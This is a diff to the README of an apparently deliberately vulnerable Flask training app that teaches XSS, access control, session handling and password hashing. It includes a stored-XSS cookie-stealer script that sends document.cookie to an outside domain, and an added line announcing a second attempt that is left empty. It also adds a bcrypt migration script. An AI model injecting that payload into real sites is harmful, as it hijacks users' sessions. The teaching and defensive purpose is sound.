@@ -1,7 +1,18 @@
 ## Cyber Test System
- This is build in python flask framework, its developed to help in understanding of cyber security concepts such as Cross SIte Scripting, Broken Access Control, Session Managements
+ This is build in python flask framework, its developed to help in understanding of cyber security concepts such as Cross SIte Scripting, Broken Access Control, Session Managements,Logging and monitoring, authentication
 
  ## Set Up
+ Backend: Python (Flask Framework)
+
+ Database: MySQL / MariaDB
+
+ Frontend: HTML, Bootstrap
+
+ Database Access: PyMySQL
+
+ Input Sanitisation: Bleach
+
+ Logging: Python logging with RotatingFileHandler
 
  ### Installation
 
@@ -19,9 +30,9 @@
 
  Login Credentials
 
+ ![alt text](<Screenshot (39).png>)
 
-  ![Alt text](db.png)
-
+ ![alt text](db.png)
 
  The Application demonstrates how to Solve Broken Access Control Issues in Cyber Security by having different users have access to specific functions in the System. 
 
@@ -88,7 +99,7 @@ Once logged in as admin, click view messages.
 What happens?<br>
 The Javascript injected or stored in one of the messages, executes!
 <br>
-![Alt text](image.png)
+![alt text](image.png)
 <br>
 This means the attacker manages to execute their codes in your own application!
 <br>
@@ -103,12 +114,13 @@ Here is an example of Javascript Cookie stealer that can be injected and stored,
 Below code we steal victim's data stored in browser, i.e sessions and send to the attacker through https://coding.co.ke/ss/ domain. <br>
 
 Try Inject below code as a message in our App<br>
+This was our first attempt
 
       <script>
          document.location='https://coding.co.ke/ss/cookiestealer.php?c='+document.cookie;
       </script>
-
-
+Then this was our second attempt
+      
 
  ### XSS Protection
  To protect against stored XSS, follow these best practices:
@@ -281,6 +293,41 @@ Updated /signin route <br>
 
          else:
             return render_template('signin.html')
+### Part 4- Hashing Passwords
+First you have to create a file 
+
+For our case i named it hash_passwords.py
+
+the copy paste this code into the file
+import pymysql
+import bcrypt
+
+db = pymysql.connect(
+    host="localhost",
+    user="root",
+    password="",
+    database="CyberTestSystem"
+)
+
+cursor = db.cursor()
+cursor.execute("SELECT user_id, password FROM users")
+users = cursor.fetchall()
+
+for user_id, plain_pw in users:
+    # Skip already hashed passwords
+    if plain_pw.startswith("$2b$"):
+        continue
+
+    hashed = bcrypt.hashpw(plain_pw.encode(), bcrypt.gensalt())
+    cursor.execute(
+        "UPDATE users SET password=%s WHERE user_id=%s",
+        (hashed.decode(), user_id)
+    )
+
+db.commit()
+db.close()
+
+print("Passwords successfully hashed.")
 
 
 
